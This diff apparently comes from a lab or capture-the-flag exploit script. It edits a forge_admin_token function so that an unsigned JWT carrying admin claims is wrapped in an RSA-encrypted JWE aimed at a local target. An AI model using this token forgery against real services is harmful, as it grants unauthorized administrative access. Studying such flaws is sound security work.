@@ -11,7 +11,7 @@ from pathlib import Path
 
 import paramiko
 import requests
-from jwcrypto import jwk, jwe
+from jwcrypto import jwk, jwt as jwcrypto_jwt
 
 TARGET = os.environ.get("TARGET", "http://127.0.0.1:8080").rstrip("/")
 SSH_HOST = os.environ.get("SSH_HOST", "127.0.0.1")
@@ -76,17 +76,17 @@ def forge_admin_token():
     inner_payload = b64url(json.dumps(claims, separators=(",", ":")).encode())
     plain_jwt = inner_header + "." + inner_payload + "."
 
-    encrypted = jwe.JWE(
-        plaintext=plain_jwt.encode(),
-        protected=json.dumps({
+    encrypted = jwcrypto_jwt.JWT(
+        header={
             "alg": "RSA-OAEP-256",
             "enc": "A128GCM",
             "cty": "JWT",
             "kid": key_data.get("kid", "enc-key-1"),
-        }),
-        recipient=public_key,
+        },
+        claims=plain_jwt,
     )
-    return encrypted.serialize(compact=True)
+    encrypted.make_encrypted_token(public_key)
+    return encrypted.serialize()
 
 
 def check_public_business():
